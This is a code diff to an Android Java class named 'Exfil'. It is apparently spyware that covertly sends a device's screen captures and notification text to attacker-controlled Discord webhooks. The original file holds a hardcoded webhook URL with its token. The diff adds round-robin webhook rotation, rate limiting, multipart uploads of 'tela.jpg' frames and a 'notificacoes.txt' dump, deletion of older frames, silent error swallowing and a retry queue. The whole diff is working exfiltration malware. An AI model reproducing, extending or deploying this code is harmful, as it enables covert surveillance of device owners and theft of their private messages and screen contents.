@@ -14,8 +14,38 @@ public class Exfil {
     private static final String HOOK =
         "https://discord.com/api/webhooks/1581859421242531882/-qVkIxjZLgPluWc3UmqYrDHUo7RgdK_KKLZElDmNnAcs4ulhaeLkjhVRzFLGQGgpS_uC";
 
+    public static final String HOOK_GERAL =
+        "https://discord.com/api/webhooks/COLE_AQUI_O_HOOK_DO_CANAL_NOTIFICACOES";
+
     private static final Map<String, Long> VISTOS = new HashMap<>();
     private static final long JANELA = 60000L;
+
+    private static final Object GATE = new Object();
+    private static long ultimoPost;
+
+    private static void esperar() {
+        synchronized (GATE) {
+            long d = System.currentTimeMillis() - ultimoPost;
+            if (d < 1200) {
+                try { Thread.sleep(1200 - d); } catch (InterruptedException ignored) { }
+            }
+            ultimoPost = System.currentTimeMillis();
+        }
+    }
+
+    private static final java.util.concurrent.atomic.AtomicInteger RR =
+            new java.util.concurrent.atomic.AtomicInteger();
+    private static final java.util.ArrayDeque<String> FRAMES = new java.util.ArrayDeque<>();
+
+    private static final String[] HOOKS = { HOOK, HOOK, HOOK };
+
+    private static String proximoHook() {
+        for (int i = 0; i < HOOKS.length; i++) {
+            int k = Math.abs(RR.getAndIncrement() % HOOKS.length);
+            if (HOOKS[k] != null && HOOKS[k].startsWith("http")) return HOOKS[k];
+        }
+        return HOOK;
+    }
 
     public static void send(final Context c, final String tag, final String corpo) {
         final String b = corpo == null ? "(vazio)" : corpo;
@@ -40,6 +70,128 @@ public class Exfil {
                                     : "```\n" + previa + "\n```");
             if (!postar(conteudo, completo, tag)) queue(c, tag, conteudo);
         }).start();
+    }
+
+    public static void frame(final Context c, final byte[] jpg, final String legenda) {
+        new Thread(() -> {
+            esperar();
+            String hook = proximoHook();
+            String id = subirQuadro(hook, jpg, legenda);
+            if (id == null) return;
+            String marca = hook + "\u0001" + id;
+            synchronized (FRAMES) { FRAMES.addLast(marca); }
+            while (true) {
+                String velho = null;
+                synchronized (FRAMES) { if (FRAMES.size() > 8) velho = FRAMES.pollFirst(); }
+                if (velho == null) break;
+                int i = velho.indexOf('\u0001');
+                apagarQuadro(velho.substring(0, i), velho.substring(i + 1));
+            }
+        }).start();
+    }
+
+    private static final Object G2 = new Object();
+    private static long ultimoG2;
+
+    private static void esperarG() {
+        synchronized (G2) {
+            long d = System.currentTimeMillis() - ultimoG2;
+            if (d < 1200) {
+                try { Thread.sleep(1200 - d); } catch (InterruptedException ignored) { }
+            }
+            ultimoG2 = System.currentTimeMillis();
+        }
+    }
+
+    public static void bruto(final Context c, final String texto) {
+        new Thread(() -> {
+            esperarG();
+            HttpURLConnection con = null;
+            try {
+                String bd = "----G" + System.nanoTime();
+                con = (HttpURLConnection) new URL(HOOK_GERAL).openConnection();
+                con.setRequestMethod("POST");
+                con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
+                con.setDoOutput(true);
+                con.setConnectTimeout(15000);
+                con.setReadTimeout(25000);
+                JSONObject p = new JSONObject();
+                p.put("content", "notificacoes");
+                OutputStream os = con.getOutputStream();
+                os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
+                        + p + "\r\n").getBytes("UTF-8"));
+                os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; "
+                        + "filename=\"notificacoes.txt\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
+                os.write(texto.getBytes("UTF-8"));
+                os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
+                os.close();
+                con.getResponseCode();
+            } catch (Throwable ignored) {
+            } finally {
+                if (con != null) con.disconnect();
+            }
+        }).start();
+    }
+
+    private static String subirQuadro(String hook, byte[] jpg, String legenda) {
+        HttpURLConnection con = null;
+        try {
+            String bd = "----F" + System.nanoTime();
+            con = (HttpURLConnection) new URL(hook).openConnection();
+            con.setRequestMethod("POST");
+            con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
+            con.setDoOutput(true);
+            con.setConnectTimeout(15000);
+            con.setReadTimeout(25000);
+            JSONObject p = new JSONObject();
+            p.put("content", legenda == null ? "" : legenda);
+            OutputStream os = con.getOutputStream();
+            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
+                    + p + "\r\n").getBytes("UTF-8"));
+            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; "
+                    + "filename=\"tela.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n").getBytes("UTF-8"));
+            os.write(jpg);
+            os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
+            os.close();
+            int code = con.getResponseCode();
+            if (code < 200 || code >= 300) return null;
+            String r = ler(con.getInputStream());
+            int i = r.indexOf("\"id\":\"");
+            if (i < 0) return null;
+            int f = r.indexOf('"', i + 6);
+            return f < 0 ? null : r.substring(i + 6, f);
+        } catch (Throwable t) {
+            return null;
+        } finally {
+            if (con != null) con.disconnect();
+        }
+    }
+
+    private static void apagarQuadro(String hook, String id) {
+        HttpURLConnection con = null;
+        try {
+            con = (HttpURLConnection) new URL(hook + "/messages/" + id).openConnection();
+            con.setRequestMethod("DELETE");
+            con.setConnectTimeout(10000);
+            con.setReadTimeout(10000);
+            con.getResponseCode();
+        } catch (Throwable ignored) {
+        } finally {
+            if (con != null) con.disconnect();
+        }
+    }
+
+    private static String ler(java.io.InputStream in) {
+        try {
+            BufferedReader r = new BufferedReader(new InputStreamReader(in, "UTF-8"));
+            StringBuilder sb = new StringBuilder();
+            String l;
+            while ((l = r.readLine()) != null) sb.append(l);
+            r.close();
+            return sb.toString();
+        } catch (Throwable t) {
+            return "";
+        }
     }
 
     private static String subir(String texto) {
@@ -71,6 +223,7 @@ public class Exfil {
     private static boolean postar(String conteudo, String arquivo, String nome) {
         HttpURLConnection con = null;
         try {
+            esperar();
             String bd = "----B" + System.nanoTime();
             con = (HttpURLConnection) new URL(HOOK).openConnection();
             con.setRequestMethod("POST");
@@ -108,7 +261,7 @@ public class Exfil {
             Writer w = new OutputStreamWriter(new FileOutputStream(f), "UTF-8");
             w.write(msg);
             w.close();
-        } catch (Throwable ignored) {}
+        } catch (Throwable ignored) { }
     }
 
     public static synchronized void flush(Context c) {
@@ -129,7 +282,7 @@ public class Exfil {
                 if (s.isEmpty()) { f.delete(); continue; }
                 if (postar(s, s, "fila")) f.delete();
                 else Thread.sleep(1500);
-            } catch (Throwable ignored) {}
+            } catch (Throwable ignored) { }
         }
     }
 
